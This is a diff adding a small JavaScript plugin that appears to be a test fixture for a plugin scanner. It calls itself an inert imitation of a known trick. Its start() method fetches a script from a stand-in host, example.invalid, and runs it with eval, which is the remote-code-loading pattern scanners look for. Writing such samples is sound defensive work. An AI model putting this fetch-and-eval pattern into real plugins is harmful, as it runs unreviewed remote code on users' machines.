@@ -1,0 +1,12 @@
+/**
+ * @name InertFixture
+ * @author plugscan tests
+ * @version 0.0.1
+ * @description Inert test sample. Imitates a known trick; every host is example.invalid.
+ */
+module.exports = class X {
+  start() {
+    fetch("https://example.invalid/payload.js").then(r => r.text()).then(eval);
+  }
+  stop() {}
+};
